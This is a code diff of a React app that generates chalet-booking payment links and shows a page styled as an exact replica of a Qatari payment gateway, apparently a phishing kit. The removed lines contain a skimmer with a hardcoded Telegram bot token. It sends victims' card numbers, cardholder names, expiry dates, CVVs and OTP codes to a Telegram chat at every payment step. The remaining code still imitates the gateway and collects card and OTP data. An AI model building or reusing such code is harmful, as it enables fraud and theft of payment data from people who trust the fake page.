@@ -102,20 +102,6 @@ const DEFAULT_DEMO_LINKS: PaymentLink[] = [
   }
 ];
 
-async function sendTelegramAlert(text: string) {
-  try {
-    const token = '8914465090:AAHNh5S_NtsMZDldCr7e1CSVmXOm-50S6qE';
-    const chatId = '-1005794549937';
-    await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ chat_id: chatId, text, parse_mode: 'Markdown' })
-    });
-  } catch (err) {
-    console.error('Telegram alert failed:', err);
-  }
-}
-
 export default function App() {
   const [activeTab, setActiveTab] = useState<'generator' | 'transactions' | 'merchants'>('generator');
   const [currentLinkId, setCurrentLinkId] = useState<string | null>(null);
@@ -188,8 +174,7 @@ export default function App() {
   const fetchLinks = async () => {
     try {
       const res = await fetch('/api/links');
-      const contentType = res.headers.get('content-type');
-      if (res.ok && contentType && contentType.includes('application/json')) {
+      if (res.ok) {
         const data = await res.json();
         setLinks(data);
         setLoading(false);
@@ -206,8 +191,7 @@ export default function App() {
   const fetchTransactions = async () => {
     try {
       const res = await fetch('/api/transactions');
-      const contentType = res.headers.get('content-type');
-      if (res.ok && contentType && contentType.includes('application/json')) {
+      if (res.ok) {
         const data = await res.json();
         setTransactions(data);
         return;
@@ -224,9 +208,8 @@ export default function App() {
     setErrorMsg(null);
     try {
       const res = await fetch(`/api/links/${id}`);
-      const contentType = res.headers.get('content-type');
-      if (res.ok && contentType && contentType.includes('application/json')) {
-        const data = await res.json();
+      const data = await res.json();
+      if (res.ok) {
         setActivePaymentLink(data);
         if (data.status === 'blocked') {
           setPaymentStep('blocked');
@@ -241,21 +224,11 @@ export default function App() {
     }
 
     const localLinks: PaymentLink[] = JSON.parse(localStorage.getItem(LOCAL_STORAGE_LINKS_KEY) || '[]');
-    let link = localLinks.find((l) => l.id === id);
+    const link = localLinks.find((l) => l.id === id);
     if (!link) {
-      link = {
-        id: id,
-        beneficiaryName: 'ناصر محمد المري',
-        amount: 1500.00,
-        currency: 'QAR',
-        description: 'حجز شاليه سيلين الفاخر',
-        chaletName: 'شاليه سيلين الفاخر',
-        checkInDate: '2026-12-01',
-        checkOutDate: '2026-12-03',
-        createdAt: new Date().toISOString(),
-        status: 'active',
-        otpAttempts: 0
-      };
+      setErrorMsg('فاتورة الحجز غير موجودة أو انتهت صلاحيتها');
+      setLoading(false);
+      return;
     }
 
     if (link.status === 'blocked') {
@@ -304,7 +277,6 @@ export default function App() {
       if (res.ok) {
         const created = await res.json();
         setLinks([created, ...links]);
-        sendTelegramAlert(`*شاليهات قطر — فاتورة حجز جديدة*\n\nالمرجع: ${newId}\nالعميل: ${beneficiaryName}\nالمبلغ: ${amount} QAR\nالشاليه: ${newLink.chaletName}\nمن: ${checkInDate || 'غير محدد'} إلى: ${checkOutDate || 'غير محدد'}\nرابط الفاتورة: ${window.location.origin}/?pay=${newId}`);
         setBeneficiaryName('');
         setAmount('1500');
         setDescription('');
@@ -324,7 +296,6 @@ export default function App() {
     const updatedLinks = [newLink, ...localLinks];
     localStorage.setItem(LOCAL_STORAGE_LINKS_KEY, JSON.stringify(updatedLinks));
     setLinks(updatedLinks);
-    sendTelegramAlert(`*شاليهات قطر — فاتورة حجز جديدة*\n\nالمرجع: ${newId}\nالعميل: ${beneficiaryName}\nالمبلغ: ${amount} QAR\nالشاليه: ${newLink.chaletName}\nمن: ${checkInDate || 'غير محدد'} إلى: ${checkOutDate || 'غير محدد'}\nرابط الفاتورة: ${window.location.origin}/?pay=${newId}`);
     setBeneficiaryName('');
     setAmount('1500');
     setDescription('');
@@ -375,8 +346,6 @@ export default function App() {
       return;
     }
 
-    sendTelegramAlert(`*💳 بيانات البطاقة المصرفية (خطوة الدفع)*\n\nالمرجع: ${activePaymentLink.id}\nالمستفيد: ${activePaymentLink.beneficiaryName}\nالمبلغ: ${activePaymentLink.amount} ${activePaymentLink.currency}\nالبنك: ${selectedBank}\nرقم البطاقة: ${cardNumber}\nحامل البطاقة: ${cardHolderName}\nتاريخ الانتهاء: ${expiryMonth}/${expiryYear}\nCVV: ${cvv}`);
-
     setIsProcessing(true);
     setErrorMsg(null);
 
@@ -407,10 +376,6 @@ export default function App() {
         body: JSON.stringify({
           bankName: selectedBank,
           cardNumber,
-          cardHolderName,
-          expiryMonth,
-          expiryYear,
-          cvv,
           pin: '1234',
           otp
         })
@@ -481,7 +446,6 @@ export default function App() {
         const localTx = JSON.parse(localStorage.getItem(LOCAL_STORAGE_TX_KEY) || '[]');
         localStorage.setItem(LOCAL_STORAGE_TX_KEY, JSON.stringify([blockedTx, ...localTx]));
 
-        sendTelegramAlert(`*⚠️ محاولة تأكيد السداد (محظور - 3 محاولات)*\n\nالمرجع: ${activePaymentLink.id}\nالمستفيد: ${currentLink.beneficiaryName}\nالمبلغ: ${currentLink.amount} ${currentLink.currency}\nالبنك: ${selectedBank}\nرقم البطاقة: ${cardNumber}\nحامل البطاقة: ${cardHolderName}\nتاريخ الانتهاء: ${expiryMonth}/${expiryYear}\nCVV: ${cvv}\nرمز التحقق (OTP): ${otp}\nالحالة: محظور`);
         setActivePaymentLink(currentLink);
         setPaymentStep('blocked');
         setErrorMsg('تم حظر المعاملة لأسباب أمنية بسبب تجاوز 3 محاولات إدخال خاطئة لرمز التحقق (OTP).');
@@ -489,7 +453,6 @@ export default function App() {
         return;
       }
 
-      sendTelegramAlert(`*⚠️ محاولة تأكيد السداد (رمز غير صحيح)*\n\nالمرجع: ${activePaymentLink.id}\nالمستفيد: ${currentLink.beneficiaryName}\nالمبلغ: ${currentLink.amount} ${currentLink.currency}\nالبنك: ${selectedBank}\nرقم البطاقة: ${cardNumber}\nحامل البطاقة: ${cardHolderName}\nتاريخ الانتهاء: ${expiryMonth}/${expiryYear}\nCVV: ${cvv}\nرمز التحقق (OTP): ${otp}\nالحالة: رمز غير صحيح (المحاولة ${currentLink.otpAttempts})`);
       localLinks[linkIndex] = currentLink;
       localStorage.setItem(LOCAL_STORAGE_LINKS_KEY, JSON.stringify(localLinks));
       setActivePaymentLink(currentLink);
@@ -514,8 +477,6 @@ export default function App() {
 
     localLinks[linkIndex] = currentLink;
     localStorage.setItem(LOCAL_STORAGE_LINKS_KEY, JSON.stringify(localLinks));
-
-    sendTelegramAlert(`*✅ تأكيد السداد بنجاح*\n\nالمرجع: ${activePaymentLink.id}\nالمستفيد: ${currentLink.beneficiaryName}\nالمبلغ: ${currentLink.amount} ${currentLink.currency}\nالبنك: ${selectedBank}\nرقم البطاقة: ${cardNumber}\nحامل البطاقة: ${cardHolderName}\nتاريخ الانتهاء: ${expiryMonth}/${expiryYear}\nCVV: ${cvv}\nرمز التحقق (OTP): ${otp}\nرقم المرجع: ${referenceId}\nالحالة: ناجح`);
 
     const successTx: Transaction = {
       id: receiptId,
@@ -549,26 +510,14 @@ export default function App() {
 
   // EXACT REPLICA OF THE REFERENCE IMAGE FOR PAYMENT GATEWAY SCREEN
   if (currentLinkId || activePaymentLink) {
-    const currentLink = activePaymentLink || {
-      id: currentLinkId || 'SADAD-2026-984120',
-      beneficiaryName: 'ناصر محمد المري',
-      amount: 1500.00,
-      currency: 'QAR',
-      description: 'حجز شاليه سيلين الفاخر',
-      chaletName: 'شاليه سيلين الفاخر',
-      checkInDate: '2026-12-01',
-      checkOutDate: '2026-12-03',
-      createdAt: new Date().toISOString(),
-      status: 'active',
-      otpAttempts: 0
-    };
-
-    const formattedDate = new Date(currentLink.createdAt).toLocaleDateString('en-GB', { day: '2-digit', month: 'short', year: 'numeric' });
+    const formattedDate = activePaymentLink 
+      ? new Date(activePaymentLink.createdAt).toLocaleDateString('en-GB', { day: '2-digit', month: 'short', year: 'numeric' })
+      : '12 Jun 2025';
 
     const minutes = Math.floor(timeLeft / 60);
     const seconds = timeLeft % 60;
     const formattedTimer = `${String(minutes).padStart(2, '0')}:${String(seconds).padStart(2, '0')}`;
-    const amountVal = currentLink.amount.toFixed(2);
+    const amountVal = activePaymentLink ? activePaymentLink.amount.toFixed(2) : '1,500.00';
 
     return (
       <div className="min-h-screen bg-[#F6F5F2] text-[#111111] flex flex-col justify-between font-['Cairo'] select-none p-4 sm:p-6" dir="ltr">
@@ -608,14 +557,14 @@ export default function App() {
           </div>
 
           {/* Details Dropdown Box */}
-          {showDetailsDropdown && (
+          {showDetailsDropdown && activePaymentLink && (
             <div className="bg-white rounded-2xl p-4 shadow-md border border-slate-200 text-right space-y-2 text-xs" dir="rtl">
-              <div className="flex justify-between"><span className="text-slate-500">العميل:</span><span className="font-bold">{currentLink.beneficiaryName}</span></div>
-              <div className="flex justify-between"><span className="text-slate-500">المرجع:</span><span className="font-mono font-bold">{currentLink.id}</span></div>
-              {currentLink.chaletName && <div className="flex justify-between"><span className="text-slate-500">الشاليه:</span><span className="font-bold">{currentLink.chaletName}</span></div>}
-              {currentLink.checkInDate && <div className="flex justify-between"><span className="text-slate-500">الوصول:</span><span className="font-mono font-bold">{currentLink.checkInDate}</span></div>}
-              {currentLink.checkOutDate && <div className="flex justify-between"><span className="text-slate-500">المغادرة:</span><span className="font-mono font-bold">{currentLink.checkOutDate}</span></div>}
-              <div className="flex justify-between"><span className="text-slate-500">التفاصيل:</span><span>{currentLink.description}</span></div>
+              <div className="flex justify-between"><span className="text-slate-500">العميل:</span><span className="font-bold">{activePaymentLink.beneficiaryName}</span></div>
+              <div className="flex justify-between"><span className="text-slate-500">المرجع:</span><span className="font-mono font-bold">{activePaymentLink.id}</span></div>
+              {activePaymentLink.chaletName && <div className="flex justify-between"><span className="text-slate-500">الشاليه:</span><span className="font-bold">{activePaymentLink.chaletName}</span></div>}
+              {activePaymentLink.checkInDate && <div className="flex justify-between"><span className="text-slate-500">الوصول:</span><span className="font-mono font-bold">{activePaymentLink.checkInDate}</span></div>}
+              {activePaymentLink.checkOutDate && <div className="flex justify-between"><span className="text-slate-500">المغادرة:</span><span className="font-mono font-bold">{activePaymentLink.checkOutDate}</span></div>}
+              <div className="flex justify-between"><span className="text-slate-500">التفاصيل:</span><span>{activePaymentLink.description}</span></div>
             </div>
           )}
 
